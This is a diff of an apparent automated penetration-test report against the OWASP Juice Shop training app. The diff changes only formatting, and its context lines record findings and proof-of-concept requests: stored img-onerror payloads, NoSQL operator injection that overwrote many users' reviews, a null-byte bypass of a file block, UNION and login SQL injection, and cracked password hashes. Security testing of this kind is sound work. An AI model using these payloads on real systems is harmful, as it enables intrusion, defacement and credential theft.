@@ -23,7 +23,7 @@ PUT http://juice:3000/api/Products/:id performs no authentication or authorizati
 
 Impact: unauthenticated integrity compromise of the entire product catalog (brand/advertising defacement, price/name tampering) plus a persistent, unauthenticated HTML-injection primitive into pages rendered to all users. Script execution was NOT demonstrated in this run (no browser navigation was performed before the budget expired; name/image reach non-bypass text/src bindings), so this is reported as the confirmed injection/access-control defect rather than a confirmed XSS.
 
-Residual state left on the target: product 1 name = <img src=x onerror=alert(46)>, product 1 description = "hello45", product 2 image = <img src=x onerror=alert(47)>, product 2 description = last attribute test, new product id 57 "StoredXSS ProductA".
+## Residual state left on the target: product 1 name = <img src=x onerror=alert(46)>, product 1 description = "hello45", product 2 image = <img src=x onerror=alert(47)>, product 2 description = last attribute test, new product id 57 "StoredXSS ProductA".
 
 **PoC:**
 
@@ -62,6 +62,7 @@ Angular sink that consumes it (main.js):
 The product-review endpoints pass the JSON body `id` field directly into a MongoDB update query without type validation. Supplying an operator object instead of a string id makes the query match every review document, so a single request modifies the entire collection. Authentication is required (admin JWT obtained via the login SQLi was used) but no ownership/role check prevents a normal user from rewriting or mass-liking all other users' reviews.
 
 Observed behaviour:
+
 - POST /rest/products/reviews {"id":{"$ne":-1}} -> 200 {"modified":1,"original":[...],"updated":[... likedBy:["admin@juice-sh.op"]]} — the $ne operator matched an arbitrary victim review (author wurstbrot) and added the attacker as liker.
 - POST {"id":{"$gt":""}} behaves identically (modified:1), confirming operator semantics rather than string comparison.
 - PATCH /rest/products/reviews {"id":{"$ne":-1},"message":"INJECTED29"} -> 200 {"modified":29, ...} i.e. the message of 29 reviews belonging to many different users was overwritten in one request. Verified afterwards: GET /rest/products/1/reviews shows both reviews (authors admin@juice-sh.op and basil@juice-sh.op) now contain message "INJECTED29".
@@ -122,6 +123,7 @@ GET /rest/products/search?q=qwerty%27%29%29%20UNION%20SELECT%201,name,2,3,4,5,6,
 The application's /ftp route blocks sensitive files with a 403 based on file extension/name check. Appending a double-encoded null byte sequence (%2500.md) makes the check see a harmless .md filename while the (double-)decoded path resolves to the protected file. Files that returned 403 directly were retrieved with 200 when the bypass was used.
 
 Observed:
+
 - GET /ftp/package.json.bak -> 403 (1934 bytes, "Forbidden")
 - GET /ftp/coupons_2013.md.bak -> 403; GET /ftp/suspicious_errors.yml -> 403
 - GET /ftp/package.json.bak%2500.md -> 200, 4263 bytes of valid JSON (package "juice-shop", version "6.2.0-SNAPSHOT" + dependency list)
@@ -315,7 +317,6 @@ Response (200): {"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9
 Also: {"email":"admin@juice-sh.op'--","password":"anything"} returns the same admin token.
 ```
 
-
 ## Facts
 
 - **#65** (observed) Finished the UNION-SQLi exfiltration by dumping all 35 Wallets rows (10-column payload) and cracked the recovered MD5 password hashes offline against rockyou.txt, recovering real plaintexts including admin@juice-sh.op=admin123 and jim@juice-sh.op=ncc-1701; the follow-up live re-authentication with those plaintexts was not executed before budget expiry.
@@ -333,15 +334,18 @@ Also: {"email":"admin@juice-sh.op'--","password":"anything"} returns the same ad
 ## Assets
 
 ### subdomain (1)
+
 - `juice`
 
 ### service (4)
+
 - `http://juice:3000|` · parent: juice
 - `http://juice:3000/socket.io/?eio=4&transport=polling|` · parent: juice
 - `|`
 - `http://juice:3000/ftp/|` · parent: juice
 
 ### endpoint (20)
+
 - `http://juice:3000/rest/products/:id/reviews|put` · parent: http://juice:3000|
 - `http://juice:3000/api/products/:id|put` · parent: http://juice:3000|
 - `http://juice:3000/api/securityanswers|post` · parent: http://juice:3000|
@@ -362,4 +366,3 @@ Also: {"email":"admin@juice-sh.op'--","password":"anything"} returns the same ad
 - `http://juice:3000/rest/products/{id}/reviews|` · parent: http://juice:3000|
 - `http://juice:3000/#/track-result?id=<orderid>|` · parent: http://juice:3000|
 - `http://juice:3000/b2b/v2|` · parent: http://juice:3000|
-
